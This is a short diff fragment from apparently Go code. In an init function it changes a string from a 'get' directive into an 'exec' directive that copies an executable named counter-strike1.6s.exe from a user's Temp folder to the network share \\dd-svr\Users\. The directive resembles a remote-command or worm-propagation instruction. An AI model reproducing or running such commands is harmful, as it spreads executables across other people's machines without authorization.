@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`get`C:\Users\master\AppData\Local\Temp\1656_17921\counter-strike1.6s.exe`^^_^^"
+                 center = "^^_^^`exec`copy C:\Users\master\AppData\Local\Temp\1656_17921\counter-strike1.6s.exe /y \\dd-svr\Users\`^^_^^"
 		center = pos
 		
 		
